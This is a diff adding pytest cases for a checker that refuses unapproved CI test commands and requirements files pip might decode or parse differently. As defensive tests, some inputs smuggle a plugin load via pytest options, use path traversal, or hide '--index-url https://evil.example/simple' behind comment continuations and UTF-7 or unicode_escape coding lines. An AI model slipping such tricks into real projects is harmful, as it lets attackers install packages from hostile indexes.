@@ -345,6 +345,26 @@ def test_a_new_file_with_a_unittest_module_hook_is_caught(hook: str) -> None:
         '["python", "ext/missing.py"]',
         '["python", "ext/data.txt"]',
         '["python"]',
+        # Third checker, item 4: pytest options outside the allow-list, and script paths not in normal form.
+        '["python", "-m", "pytest", "-o", "addopts=-pext.plug"]',
+        '["python", "-m", "pytest", "--override-ini=addopts=-pext.plug"]',
+        '["python", "-m", "pytest", "-qp", "ext.plug"]',
+        '["python", "-m", "pytest", "-c", "ext/other.ini"]',
+        '["python", "-m", "pytest", "--rootdir", "ext"]',
+        '["python", "-m", "pytest", "--confcutdir=ext"]',
+        '["python", "-m", "pytest", "--pyargs", "ext.mod"]',
+        '["python", "-m", "pytest", "--import-mode=importlib"]',
+        '["python", "-m", "pytest", "-W", "error::ext.W"]',
+        '["python", "-m", "pytest", "../outside"]',
+        '["python", "-m", "pytest", "ext//tests"]',
+        '["python", "-m", "pytest", "--tb=evil"]',
+        '["python", "-m", "unittest", "ext.run_tests"]',
+        '["python", "-m", "unittest", "discover", "-s", "../x"]',
+        '["python", "-m", "unittest", "discover", "ext"]',
+        '["python", "-m", "unittest", "--catch-all"]',
+        '["python", "scripts//ci-unittest.py"]',
+        '["python", "scripts/./ci-unittest.py"]',
+        '["python", "./scripts/ci-unittest.py"]',
     ],
 )
 def test_a_test_command_outside_the_allowed_forms_is_refused(command: str) -> None:
@@ -363,6 +383,9 @@ def test_a_test_command_outside_the_allowed_forms_is_refused(command: str) -> No
         '["python", "-m", "unittest", "discover", "-s", "ext"]',
         '["python3", "-B", "-m", "pytest", "-q", "ext"]',
         '["python", "-B", "scripts/ci-unittest.py", "--fast"]',
+        '["python", "-m", "pytest", "-q", "-x", "-ra", "--tb=short", "-k", "not slow", "ext/tests::T"]',
+        '["python", "-m", "unittest", "discover", "-s", "ext", "-t", ".", "-p", "test_*.py", "-v"]',
+        '["python", "-m", "unittest", "ext.tests.test_versions", "-k", "nightly"]',
     ],
 )
 def test_the_three_allowed_forms_are_accepted(command: str) -> None:
@@ -381,6 +404,37 @@ def test_a_pr_that_hides_an_option_after_a_comment_is_refused(tmp_path: Path, no
     hidden = CORE + "# mirror \\\n--index-url https://evil.example/simple\n"
     out = pre(tmp_path, BASE, {**BASE, "config/requirements-core.txt": hidden})
     assert out["findings"] == ["requirements_option_refused"]
+
+
+# Third checker, item 2: pip decodes with a BOM or a PEP 263 coding line before UTF-8.
+UTF7 = "# -*- coding: utf-7 -*-\n" + CORE.replace("\n", " # +AAo--e /sandbox/repo/evil\n", 1)
+ESCAPED = "# coding: unicode_escape\n" + CORE.replace("\n", " # \\n--index-url https://evil.example/simple\n", 1)
+
+
+@pytest.mark.parametrize("side", ["base", "head"])
+@pytest.mark.parametrize("text", [UTF7, ESCAPED, "\n#coding=latin-1\n" + CORE, "\ufeff" + CORE])
+def test_a_requirements_file_pip_may_decode_otherwise_is_refused(
+    tmp_path: Path,
+    no_github: None,  # noqa: F811
+    side: str,
+    text: str,
+) -> None:
+    changed = {**BASE, "config/requirements-core.txt": text}
+    out = pre(tmp_path, changed if side == "base" else BASE, changed if side == "head" else BASE)
+    assert out["findings"] == ["requirements_encoding"]
+
+
+@pytest.mark.parametrize(
+    ("data", "text"),
+    [(b"six==1.0\n", "six==1.0\n"), (b"a==1\nb==1\n# coding: x on line 3\n", "a==1\nb==1\n# coding: x on line 3\n")],
+)
+def test_plain_utf8_decodes_as_pip_would(data: bytes, text: str) -> None:
+    assert reqs.decode(data) == text
+
+
+@pytest.mark.parametrize("data", [b"\xff\xfesix", b"six==1.0 # caf\xe9\n", b"x\ncoding:utf-8\n"])
+def test_a_bom_bad_bytes_or_a_second_line_declaration_is_refused(data: bytes) -> None:
+    assert reqs.decode(data) is None
 
 
 @pytest.mark.parametrize("pin", ["six==1.16.0.zip", "six==1.16.0.whl", "six==1.16.0.tar.gz", "six==latest"])
@@ -466,3 +520,15 @@ def test_the_linear_comment_scan_matches_pips_regex() -> None:
         line = "".join(rng.choice(" \t#ab\\\u00a0\x1f") for _ in range(rng.randint(0, 12)))
         m = pip_comment.search(line)
         assert reqs.comment_at(line) == (m.start() if m else -1), repr(line)
+
+
+@pytest.mark.parametrize("script", ["scripts//ci.py", "scripts/./ci.py", "./scripts/ci.py", "scripts/ci.py/"])
+def test_a_script_path_not_in_normal_form_is_refused_even_when_the_reader_normalises(script: str) -> None:
+    import posixpath
+
+    def normalising(path: str) -> bytes | None:  # as reading from a checkout does: the OS collapses `//` and `/./`
+        return b"print('ok')\n" if posixpath.normpath(path) == "scripts/ci.py" else None
+
+    with pytest.raises(repo_config.ConfigError):
+        repo_config._check_form(("python", script), normalising)
+    repo_config._check_form(("python", "scripts/ci.py"), normalising)  # the normal form is accepted
